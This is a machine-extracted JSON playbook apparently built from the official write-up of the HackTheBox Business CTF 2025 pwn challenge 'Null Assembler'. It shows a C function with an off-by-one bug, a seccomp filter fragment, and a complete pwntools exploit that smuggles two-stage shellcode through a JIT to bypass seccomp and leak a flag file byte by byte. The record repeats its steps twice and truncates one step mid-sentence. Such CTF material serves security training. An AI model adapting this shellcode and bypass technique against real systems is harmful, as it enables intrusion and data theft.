@@ -1,0 +1,186 @@
+{
+  "id": "hackthebox-business-ctf-2025-17f4de95841d",
+  "technique_id": "TECH-A365F6BC20F05F48",
+  "name": "Synopsis",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "shellcode",
+  "platform": "Business CTF 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "Null Assembler 15th 5 2025 Prepared By: clubby789 Challenge Author: s4muii Difficulty: Easy Classification: Official",
+  "concept": "1. off-by-one error in safe_strncpy function. 2. insufficient checks in the seccomp filter.",
+  "objective": "Reproduce the documented solution for Synopsis and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Shellcoding",
+    "Seccomp bypass"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "hackthebox/business-ctf-2025",
+    "url": "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/pwn/Null%20Assembler/README.md",
+    "author": "hackthebox",
+    "license": "not stated",
+    "path": "pwn/Null Assembler/README.md",
+    "commit": "2fe100549cd0f344d2fd4bb055fb4df0679aecec",
+    "retrieved_at": "2026-11-27T10:06:30.119036+00:00",
+    "content_sha256": "3af0ae223949287edd47b9b9aaf22d1337325408cfc092dd6d3bf6fdf61dc3c8",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "54e2c9b1bf661e470c584890639ffd848ff841395c8b40c88c986a184a5643dd",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/pwn/Null%20Assembler/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/pwn/Null%20Assembler/README.md"
+  ],
+  "source_repository": "hackthebox/business-ctf-2025",
+  "author": "hackthebox",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:06:30.119071+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Synopsis",
+      "shellcode",
+      "Business CTF 2025"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "finding-the-vulnerability",
+      "phase": "analysis",
+      "title": "Finding the vulnerability",
+      "action": "1. off-by-one error in safe_strncpy function. 2. insufficient checks in the seccomp filter.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "char *safe_strncpy(char* dst, const char *restrict src,size_t dsize)\n    {\n        memcpy(dst, src, dsize);\n        dst[strlen(dst) <= dsize ? strlen(dst): dsize] = '\\0';\n        return dst;\n    }",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "finding-the-vulnerability-command-2",
+      "phase": "analysis",
+      "title": "Finding the vulnerability (command 2)",
+      "action": "1. off-by-one error in safe_strncpy function. 2. insufficient checks in the seccomp filter.\n\nDocumented artifact:\nA = sys_number\n    A >= 0x40000000 ? kill : next\n\n    A == fstat ? ok : next\n    ...",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "bpf",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "Fill the first page of code with nop instructions til you get to the second page . this is done since overwriting the idx if it's 0x000000xx will result in it being 0x0 and hence starting at the beginning of the shellcode which is not ideal and give us no benefits. Place the shellcode to open/read/write the flag in the data section of the jit. Make sure that at idx 0x100 we will jump to the middle of an instruction that will allow us to break out of the jit emitted code. Add in mprotect(data,0x1",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\ncontext.arch        = 'i386'\ncontext.log_level   = 'CRITICAL'\n\nREGS = {\n    'eax': 'h0',\n    'ebx': 'h1',\n    'ecx': 'h2',\n    'edx': 'h3',\n}\n\ndef create_atom(inst):\n    assert len(asm(inst)) <= 0x2\n    return asm(inst) + b'\\xeb'+p8(0x1) # a jump to skip the first byte of the next mov inst\n\ndef mov(reg,value):\n    return f'mov {REGS[reg]},{value}\\n'.encode()\n\ndef cmp(reg0,reg1):\n    return f'cmp {REGS[reg0]},{REGS[reg1]}\\n'.encode()\n\ndef ret():\n    return b'ret\\n'\n\ndef label(name):\n    return name.encode()+b':\\n'\n\ndef jmp(label):\n    return f'jmp {label}\\n'.encode()\n\ndef str(reg,idx):\n    return f'str {REGS[reg]},{idx}\\n'.encode()\n\ndef conn():\n    p = remote('127.0.0.1', 1234)\n    return p \n\ndef get_one_byte(idx):\n    p = conn()\n\n    sc_first_stage = b''\n    sc_first_stage += create_atom('push edi; push edi') # same opcode as push rdi\n    sc_first_stage += create_atom('mov esi,ebx')        # esi = PAGE_SIZE\n    sc_first_stage += create_atom('syscall')\n    sc_first_stage += create_atom('pop edi ; pop edi')\n    sc_first_stage += create_atom('jmp edi')\n\n    with context.local(arch='amd64',bits=64):\n        sc_second_stage = asm(f\"\"\"\n    open:\n        lea rbx, [rip+flag]\n        mov ecx,0x0\n            \n        mov eax,0x5\n        int 0x80\n    \n    read:\n        mov edi,eax\n        lea rsi,[rip+flag_bytes]\n        mov rdx,0x100\n                            \n        mov eax,SYS_read\n        syscall\n\n    exit:\n        xor edi,edi\n        lea rsi,[rip+flag_bytes]\n        mov dil,BYTE PTR[rsi+{idx}]\n\n        mov eax,SYS_exit_group\n        syscall\n                \n        flag:\n            .string \"./flag.txt\"\n                            \n        flag_bytes:\n    \"\"\").ljust(0x50,asm('nop'))\n\n    # fill the first page with some instructions with a nop slide\n    # function prologue     movs    cmps    \n    # 15                +   41*5 +  17*2 =  254\n    payload  = b''\n    payload += mov('eax',0x0)*41\n    payload += cmp('eax','ebx')*17 # just to fill up the gap\n\n    # start of our sc_first_stage execution which will call mprotect on the data section\n    for i in range(0, len(sc_first_stage), 4):   \n        payload += mov('eax',u32(sc_first_stage[i:i+4]))\n\n    # fill the data section with sc_second_stage that will have our shellcode to orw the flag\n    for i in range(0, len(sc_second_stage), 4):\n        payload += mov('eax',u32(sc_second_stage[i:i+4]))\n        payload += str('eax',i)\n\n    payload += mov('eax',0xa)   # SYS_mprotect\n    payload += mov('ebx',0x1000)\n    payload += mov('edx',0x7)\n\n    payload += label('A'*0x20)  # label to overflow\n    payload += jmp('A'*0x20)    # trigger the jump to our sc_first_stage\n    payload += ret()            # return to finish the function and start jit execution\n\n    p.sendline(payload)\n\n    byte = int(p.recvall().strip().split()[-1],base=10)\n    if byte == 0:\n        return None\n    return p8(byte)\n\nidx     = 0\nflag    = b''\n\nwith log.progress('Flag....',level=logging.CRITICAL) as l:\n    while True:\n        b = get_one_byte(idx)\n        if b == None:\n            l.success(flag.decode())\n            break\n        flag+= b\n        l.status(flag.decode())\n        idx+=1",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "finding-the-vulnerability",
+      "phase": "analysis",
+      "title": "Finding the vulnerability",
+      "action": "1. off-by-one error in safe_strncpy function. 2. insufficient checks in the seccomp filter.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "char *safe_strncpy(char* dst, const char *restrict src,size_t dsize)\n    {\n        memcpy(dst, src, dsize);\n        dst[strlen(dst) <= dsize ? strlen(dst): dsize] = '\\0';\n        return dst;\n    }",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "finding-the-vulnerability-command-2",
+      "phase": "analysis",
+      "title": "Finding the vulnerability (command 2)",
+      "action": "1. off-by-one error in safe_strncpy function. 2. insufficient checks in the seccomp filter.\n\nDocumented artifact:\nA = sys_number\n    A >= 0x40000000 ? kill : next\n\n    A == fstat ? ok : next\n    ...",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "bpf",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "Fill the first page of code with nop instructions til you get to the second page . this is done since overwriting the idx if it's 0x000000xx will result in it being 0x0 and hence starting at the beginning of the shellcode which is not ideal and give us no benefits. Place the shellcode to open/read/write the flag in the data section of the jit. Make sure that at idx 0x100 we will jump to the middle of an instruction that will allow us to break out of the jit emitted code. Add in mprotect(data,0x1",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\ncontext.arch        = 'i386'\ncontext.log_level   = 'CRITICAL'\n\nREGS = {\n    'eax': 'h0',\n    'ebx': 'h1',\n    'ecx': 'h2',\n    'edx': 'h3',\n}\n\ndef create_atom(inst):\n    assert len(asm(inst)) <= 0x2\n    return asm(inst) + b'\\xeb'+p8(0x1) # a jump to skip the first byte of the next mov inst\n\ndef mov(reg,value):\n    return f'mov {REGS[reg]},{value}\\n'.encode()\n\ndef cmp(reg0,reg1):\n    return f'cmp {REGS[reg0]},{REGS[reg1]}\\n'.encode()\n\ndef ret():\n    return b'ret\\n'\n\ndef label(name):\n    return name.encode()+b':\\n'\n\ndef jmp(label):\n    return f'jmp {label}\\n'.encode()\n\ndef str(reg,idx):\n    return f'str {REGS[reg]},{idx}\\n'.encode()\n\ndef conn():\n    p = remote('127.0.0.1', 1234)\n    return p \n\ndef get_one_byte(idx):\n    p = conn()\n\n    sc_first_stage = b''\n    sc_first_stage += create_atom('push edi; push edi') # same opcode as push rdi\n    sc_first_stage += create_atom('mov esi,ebx')        # esi = PAGE_SIZE\n    sc_first_stage += create_atom('syscall')\n    sc_first_stage += create_atom('pop edi ; pop edi')\n    sc_first_stage += create_atom('jmp edi')\n\n    with context.local(arch='amd64',bits=64):\n        sc_second_stage = asm(f\"\"\"\n    open:\n        lea rbx, [rip+flag]\n        mov ecx,0x0\n            \n        mov eax,0x5\n        int 0x80\n    \n    read:\n        mov edi,eax\n        lea rsi,[rip+flag_bytes]\n        mov rdx,0x100\n                            \n        mov eax,SYS_read\n        syscall\n\n    exit:\n        xor edi,edi\n        lea rsi,[rip+flag_bytes]\n        mov dil,BYTE PTR[rsi+{idx}]\n\n        mov eax,SYS_exit_group\n        syscall\n                \n        flag:\n            .string \"./flag.txt\"\n                            \n        flag_bytes:\n    \"\"\").ljust(0x50,asm('nop'))\n\n    # fill the first page with some instructions with a nop slide\n    # function prologue     movs    cmps    \n    # 15                +   41*5 +  17*2 =  254\n    payload  = b''\n    payload += mov('eax',0x0)*41\n    payload += cmp('eax','ebx')*17 # just to fill up the gap\n\n    # start of our sc_first_stage execution which will call mprotect on the data section\n    for i in range(0, len(sc_first_stage), 4):   \n        payload += mov('eax',u32(sc_first_stage[i:i+4]))\n\n    # fill the data section with sc_second_stage that will have our shellcode to orw the flag\n    for i in range(0, len(sc_second_stage), 4):\n        payload += mov('eax',u32(sc_second_stage[i:i+4]))\n        payload += str('eax',i)\n\n    payload += mov('eax',0xa)   # SYS_mprotect\n    payload += mov('ebx',0x1000)\n    payload += mov('edx',0x7)\n\n    payload += label('A'*0x20)  # label to overflow\n    payload += jmp('A'*0x20)    # trigger the jump to our sc_first_stage\n    payload += ret()            # return to finish the function and start jit execution\n\n    p.sendline(payload)\n\n    byte = int(p.recvall().strip().split()[-1],base=10)\n    if byte == 0:\n        return None\n    return p8(byte)\n\nidx     = 0\nflag    = b''\n\nwith log.progress('Flag....',level=logging.CRITICAL) as l:\n    while True:\n        b = get_one_byte(idx)\n        if b == None:\n            l.success(flag.decode())\n            break\n        flag+= b\n        l.status(flag.decode())\n        idx+=1",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "pwntools"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:06:30.965810+00:00",
+  "updated_at": "2026-11-27T10:06:30.965824+00:00"
+}
